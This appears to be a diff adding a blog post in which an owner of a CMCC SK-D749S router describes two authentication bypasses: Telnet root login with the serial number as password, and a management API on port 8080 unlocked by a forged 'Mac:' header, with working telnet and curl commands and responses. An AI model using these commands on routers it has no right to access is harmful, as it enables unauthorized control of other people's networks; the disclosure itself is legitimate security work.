@@ -1,0 +1,42 @@
+---
+title: "Bypass Authentication on CMCC SK-D749S"
+description: "Own your router."
+pubDate: "Nov 26 2026"
+published: true
+tags: ["security", "router", "authentication"]
+---
+
+I have a CMCC-branded SK-D749S router in my rent which doesn't have IPv6 support enabled. CMCC has been using dynamic admin passwords for several years. But today DeepSeek found new flaws for me.
+
+## 1. Telnet `admin` password is the serial number
+
+The box exposes Telnet. The admin password is just its serial number.
+
+```sh
+telnet 192.168.1.1
+# Login: admin
+# Password: <SN>      # printed on the sticker
+#                     # already root
+```
+
+## 2. API trusts `Mac:` header
+
+Port `8080` is the real JSON management backend. It keeps unauthorized requests out.
+
+```sh
+curl -X POST --data '{}' http://192.168.1.1:8080/cgi-bin/info
+# {"reason":"mac_not_match","code":"8999999","data":{}}
+```
+
+But what if you pretend you are the router?
+
+```sh
+curl -X POST -H "Mac: <DEVICE_MAC>" --data '{}' http://192.168.1.1:8080/cgi-bin/info
+# {"data":{}}
+```
+
+The gate opens and the admin API is reachable. Classic CWE-290 — authenticating on client-supplied input.
+
+## Takeaway
+
+Now I can own my router.
